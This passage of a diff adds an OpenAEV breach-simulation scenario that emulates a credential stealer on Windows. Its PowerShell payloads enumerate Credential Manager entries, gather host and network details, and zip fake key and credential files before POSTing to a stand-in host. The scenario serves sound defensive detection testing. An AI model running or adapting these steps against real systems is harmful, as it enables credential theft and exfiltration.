+          "command_content": "$dir = Join-Path $env:ProgramData 'serdia-lab'\n$manifest = Join-Path $dir 'collection-manifest.txt'\ntry {\n  New-Item -ItemType Directory -Path $dir -Force -ErrorAction Stop | Out-Null\n  Write-Output '[*] SERDIA-LAB emulation: credential store enumeration and host discovery (entry names only, no secrets read)'\n  $raw = @(& cmdkey.exe /list 2>$null)\n  $names = @($raw | ForEach-Object { if ($_ -match '^\\s*Target:\\s*(.+?)\\s*$') { $Matches[1] } } | Where-Object { $_ } | Sort-Object -Unique)\n  $si = @(& systeminfo.exe /fo csv 2>$null | ConvertFrom-Csv)\n  $hn = $env:COMPUTERNAME; $osn = 'unknown'; $osv = 'unknown'\n  if ($si.Count -gt 0) { $v = @($si[0].PSObject.Properties | ForEach-Object { $_.Value }); if ($v.Count -ge 3) { $hn = $v[0]; $osn = $v[1]; $osv = $v[2] } }\n  $ipcfg = @(& ipconfig.exe /all 2>$null)\n  $ipv4 = @($ipcfg | Where-Object { $_ -match 'IPv4' } | ForEach-Object { if ($_ -match '(\\d{1,3}(?:\\.\\d{1,3}){3})') { $Matches[1] } } | Sort-Object -Unique)\n  $adapters = @($ipcfg | Where-Object { $_ -match '^\\S.*:\\s*$' }).Count\n  $lines = @('SERDIA-LAB-SENTINEL collection manifest (emulation artifact, entry names only, no secrets)')\n  $lines += ('host=' + $hn)\n  $lines += ('os=' + $osn + ' | version=' + $osv)\n  $lines += ('network: adapters=' + $adapters + ' ipv4=' + ($ipv4 -join ','))\n  $lines += ('credential_entries=' + $names.Count)\n  foreach ($n in $names) { $lines += ('entry=' + $n) }\n  Set-Content -LiteralPath $manifest -Value $lines -Encoding UTF8 -Force -ErrorAction Stop\n  foreach ($n in $names) { Write-Output ('[+] SERDIA-LAB-CRED-ENTRY: ' + $n) }\n  Write-Output ('[*] host=' + $hn + ' os=' + $osn + ' version=' + $osv + ' adapters=' + $adapters + ' ipv4=' + ($ipv4 -join ','))\n  Write-Output ('[+] SERDIA-LAB-SENTINEL status=COMPLETE entries=' + $names.Count)\n  exit 0\n} catch {\n  Write-Output ('[!] SERDIA-LAB-SENTINEL status=ERROR reason=' + ($_.Exception.Message -replace '[\\r\\n]+', ' '))\n  exit 1\n}",
+          "command_executor": "psh",
+          "payload_arguments": [],
+          "payload_cleanup_command": "$dir = Join-Path $env:ProgramData 'serdia-lab'\nRemove-Item -LiteralPath $dir -Recurse -Force -ErrorAction Ignore\nif (Test-Path -LiteralPath $dir) { Write-Output '[!] residual artifacts: 1'; exit 1 } else { Write-Output '[*] residual artifacts: 0'; exit 0 }",
+          "payload_cleanup_executor": "psh",
+          "payload_description": "Emulates the credential-store enumeration and host discovery stage of the SerDia updater supply-chain credential stealer (T1555.004, T1082, T1016). Lists Windows Credential Manager entry names with cmdkey /list (no passwords or secret material are read), collects a host and OS summary with systeminfo and a network configuration summary with ipconfig, and writes one manifest file, C:\\ProgramData\\serdia-lab\\collection-manifest.txt, holding only the entry names and the discovery summary. No network connection, no persistence, no registry or privilege change. The cleanup deletes C:\\ProgramData\\serdia-lab.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {
+            "DETECTION": [
+              "EDR",
+              "XDR",
+              "SIEM"
+            ],
+            "PREVENTION": [
+              "EDR",
+              "XDR"
+            ]
+          },
+          "payload_external_id": "c81da314-df14-51d8-952b-87f57a04d36d",
+          "payload_id": "85473270-3a79-58a0-91fa-3e6b0e015650",
+          "payload_name": "SerDia Stealer - Credential Manager and Host Discovery",
+          "payload_output_parsers": [
+            {
+              "output_parser_contract_output_elements": [
+                {
+                  "contract_output_element_id": "556c56a9-b653-48e1-ae13-98514ab3f58e",
+                  "contract_output_element_is_finding": true,
+                  "contract_output_element_key": "sentinel_status",
+                  "contract_output_element_name": "Emulation sentinel status",
+                  "contract_output_element_regex_groups": [
+                    {
+                      "regex_group_field": "text",
+                      "regex_group_id": "c9aa70af-38cc-4ed0-824c-bd239f185e26",
+                      "regex_group_index_values": "$1$"
+                    }
+                  ],
+                  "contract_output_element_rule": "SERDIA-LAB-SENTINEL status=(\\S+)",
+                  "contract_output_element_tags": [],
+                  "contract_output_element_type": "text"
+                },
+                {
+                  "contract_output_element_id": "b454e8dc-aa5a-443d-93b9-2b0b5f09e732",
+                  "contract_output_element_is_finding": true,
+                  "contract_output_element_key": "credential_entry",
+                  "contract_output_element_name": "Credential Manager entry name",
+                  "contract_output_element_regex_groups": [
+                    {
+                      "regex_group_field": "text",
+                      "regex_group_id": "8d00f458-40da-4ce1-96c3-c2af5283faf3",
+                      "regex_group_index_values": "$1$"
+                    }
+                  ],
+                  "contract_output_element_rule": "SERDIA-LAB-CRED-ENTRY: ([^\\r\\n]+)",
+                  "contract_output_element_tags": [],
+                  "contract_output_element_type": "text"
+                }
+              ],
+              "output_parser_id": "f5d449c8-e144-4fc3-bd3c-8a33c7156e1f",
+              "output_parser_mode": "STDOUT",
+              "output_parser_type": "REGEX"
+            }
+          ],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [
+          "text"
+        ],
+        "injector_contract_tags": [
+          "5cd0a6a3-fd12-56c4-af8d-ec53a1144eca"
+        ],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "3. Enumerate Credential Manager and discover the host (T1555.004, T1082, T1016)"
+    },
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "expectations": [
+          {
+            "expectation_name": "Collection and HTTPS exfiltration attempt is detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_name": "Collection and HTTPS exfiltration attempt is prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 180,
+      "inject_depends_on": [],
+      "inject_description": "Emulates the stealer collecting local credential files and private keys, archiving them under C:\\ProgramData, and exfiltrating over HTTPS. Inert: it creates and sends only non-secret lab sentinel files and the only network destination is the user's own authorized host. Cleanup removes the staging folder.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "f7b17950-298b-586b-987b-f66dc3a373af",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "0f14552b-13c7-59f5-b008-552b15c46c20",
+          "domains": [
+            {
+              "domain_color": "#9933CC",
+              "domain_id": "30939161-a37c-5880-9844-e33eeb9183d0",
+              "domain_name": "Data Exfiltration"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "NDR",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "SIEM",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "SerDia Stealer - file staging and HTTPS exfil emulation",
+            "fr": "SerDia Stealer - file staging and HTTPS exfil emulation"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": "Adversaries may search local system sources, such as file systems, configuration files, local databases, or virtual machine files, to find files of interest and sensitive data prior to Exfiltration.\n\nAdversaries may do this using a [Command and Scripting Interpreter](https://attack.mitre.org/techniques/T1059), such as [cmd](https://attack.mitre.org/software/S0106) as well as a [Network Device CLI](https://attack.mitre.org/techniques/T1059/008), which have functionality to interact with the file system to gather information.(Citation: show_run_config_cmd_cisco) Adversaries may also use [Automated Collection](https://attack.mitre.org/techniques/T1119) on the local system.\n",
+            "attack_pattern_external_id": "T1005",
+            "attack_pattern_id": "a0826eb5-0530-5517-aa63-9e284c8c4201",
+            "attack_pattern_kill_chain_phases": [],
+            "attack_pattern_name": "Data from Local System"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"0f14552b-13c7-59f5-b008-552b15c46c20\",\"domains\":[{\"domain_color\":\"#9933CC\",\"domain_id\":\"30939161-a37c-5880-9844-e33eeb9183d0\",\"domain_name\":\"Data Exfiltration\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"NDR\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"SIEM\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"SerDia Stealer - file staging and HTTPS exfil emulation\",\"fr\":\"SerDia Stealer - file staging and HTTPS exfil emulation\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "30939161-a37c-5880-9844-e33eeb9183d0"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "0f14552b-13c7-59f5-b008-552b15c46c20",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "SerDia Stealer - file staging and HTTPS exfil emulation",
+          "fr": "SerDia Stealer - file staging and HTTPS exfil emulation"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "$ErrorActionPreference='Stop'\n$base='C:\\ProgramData\\serdia-lab'; $col=Join-Path $base 'collection'; $zip=Join-Path $base 'staged.zip'\nNew-Item -ItemType Directory -Force -Path $col | Out-Null\n$marker='LAB-SENTINEL-NOT-A-REAL-SECRET'\n$files=@('fake-ssh-id_rsa.lab.txt','fake-cloud-creds.lab.txt','fake-browser-logins.lab.txt')\nforeach($f in $files){ Set-Content -LiteralPath (Join-Path $col $f) -Value $marker -Encoding ascii }\n$items = @(Get-ChildItem -LiteralPath $col -File)\n$items | ForEach-Object { Write-Output ('SERDIA_LAB staged file: '+$_.Name) }\nif(Test-Path -LiteralPath $zip){ Remove-Item -LiteralPath $zip -Force -ErrorAction Ignore }\nCompress-Archive -LiteralPath ($items | ForEach-Object { $_.FullName }) -DestinationPath $zip -Force\n$status='SENT'\ntry { $resp = Invoke-WebRequest -Uri 'https://host.example.com/' -Method POST -Body 'serdia-lab-inert-beacon' -TimeoutSec 15 -UseBasicParsing; $status = 'HTTP_' + [int]$resp.StatusCode } catch { $status='SENT_NO_RESPONSE' }\nWrite-Output ('SERDIA_LAB exfil status: '+$status)\nexit 0",
+          "command_executor": "psh",
+          "payload_arguments": [],
+          "payload_cleanup_command": "Remove-Item -Path 'C:\\ProgramData\\serdia-lab' -Recurse -Force -ErrorAction Ignore; exit 0",
+          "payload_cleanup_executor": "psh",
+          "payload_description": "Safe-by-design, fully inert emulation of the SerDia updater supply-chain credential stealer's local credential-file collection, staging and HTTPS exfiltration-attempt stage, for authorized lab Windows endpoint-behaviour emulation.\n\nInert by construction: reads NO real credential file, SSH key, cloud token or secret. It CREATES benign sentinel files under C:\\ProgramData\\serdia-lab\\collection\\ (fake-ssh-id_rsa.lab.txt, fake-cloud-creds.lab.txt, fake-browser-logins.lab.txt), each containing only the obvious non-secret marker LAB-SENTINEL-NOT-A-REAL-SECRET, then archives them into C:\\ProgramData\\serdia-lab\\staged.zip (emulates collection from local system, T1005), then attempts a single short-timeout HTTPS POST of that inert archive to host.example.com and completes whether or not it is accepted (the connection result is the emulated exfil signal). Replace host.example.com with an authorized destination you control before running.\n\nNo C2, no callback, no credential/token, no real secret is ever sent. Idempotent; cleanup removes C:\\ProgramData\\serdia-lab\\ recursively.\n\nEmulates (behaviourally): Credentials In Files (T1552.001), Private Keys (T1552.004), Data from Local System (T1005), Exfiltration Over Alternative Protocol: HTTPS (T1048.002).",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {
+            "DETECTION": [
+              "EDR",
+              "XDR",
+              "SIEM"
+            ],
+            "PREVENTION": [
+              "EDR",
+              "XDR",
+              "NDR"
+            ]
+          },
+          "payload_external_id": "fa394ccf-a02e-57ab-aa3b-8c82d55c061d",
+          "payload_id": "c03cb5cf-5238-54b5-90c0-4376cb1179d7",
+          "payload_name": "SerDia Stealer - file staging and HTTPS exfil emulation",
+          "payload_output_parsers": [
+            {
+              "output_parser_contract_output_elements": [
+                {
+                  "contract_output_element_id": "17ed2436-b2f3-4676-8ef6-4a59b1e1cd44",
+                  "contract_output_element_is_finding": true,
+                  "contract_output_element_key": "text",
+                  "contract_output_element_name": "Text",
+                  "contract_output_element_regex_groups": [
+                    {
+                      "regex_group_field": "text",
+                      "regex_group_id": "a98e57cc-4726-4af3-bd9d-2e99eabea7dd",
+                      "regex_group_index_values": "$1$"
+                    }
+                  ],
+                  "contract_output_element_rule": "SERDIA_LAB staged file: ([^\\r\\n]+)",
+                  "contract_output_element_tags": [],
+                  "contract_output_element_type": "text"
+                },
+                {
+                  "contract_output_element_id": "4ee45834-8618-45f2-b2d5-c5491d4a3f1b",
+                  "contract_output_element_is_finding": true,
+                  "contract_output_element_key": "text_2",
+                  "contract_output_element_name": "Text",
+                  "contract_output_element_regex_groups": [
+                    {
+                      "regex_group_field": "text",
+                      "regex_group_id": "10391ed9-66e7-4c49-bd3b-70fcb937571e",
+                      "regex_group_index_values": "$1$"
+                    }
+                  ],
+                  "contract_output_element_rule": "SERDIA_LAB exfil status: ([^\\r\\n]+)",
+                  "contract_output_element_tags": [],
+                  "contract_output_element_type": "text"
+                }
+              ],
+              "output_parser_id": "fadeca87-9228-417e-b12a-bae128772aec",
+              "output_parser_mode": "STDOUT",
+              "output_parser_type": "REGEX"
+            }
+          ],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [
+          "text"
+        ],
+        "injector_contract_tags": [
+          "5cd0a6a3-fd12-56c4-af8d-ec53a1144eca"
+        ],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "4. Stage collected files and attempt inert HTTPS exfiltration (T1005, T1552.001, T1552.004, T1048.002)"
+    }
+  ],
+  "scenario_organizations": [],
+  "scenario_tags": [
+    {
+      "tag_color": "#0652ca",
+      "tag_id": "0f152c52-4007-525b-9c39-6b95aea102de",
+      "tag_name": "windows"
+    },
+    {
+      "tag_color": "#ef4444",
+      "tag_id": "4fe166a6-78b2-5c38-b9ad-abfa0d68e45d",
+      "tag_name": "source:atomic-red-team"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "572169a3-f949-51b4-a568-7a097a141d59",
+      "tag_name": "executor:powershell"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "5cd0a6a3-fd12-56c4-af8d-ec53a1144eca",
+      "tag_name": "ai generated"
+    },
+    {
+      "tag_color": "#8e44ad",
+      "tag_id": "6d641383-89d3-57f1-8407-a8b8efc2de6b",
+      "tag_name": "requires:openaev_implant"
+    },
+    {
+      "tag_color": "#00a2ed",
+      "tag_id": "bf308058-ad76-56cf-b2d6-d93d2ac6131b",
+      "tag_name": "security coverage: windows"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "ca959996-4b01-5278-a1f2-e3cb0e0395a8",
+      "tag_name": "technique:t1547.001"
+    },
+    {
+      "tag_color": "#10b981",
+      "tag_id": "cb20b19d-0058-5d29-8628-ef09152d27aa",
+      "tag_name": "platform:windows"
+    }
+  ],
+  "scenario_teams": [],
+  "scenario_users": [],
+  "scenario_variables": []
+}
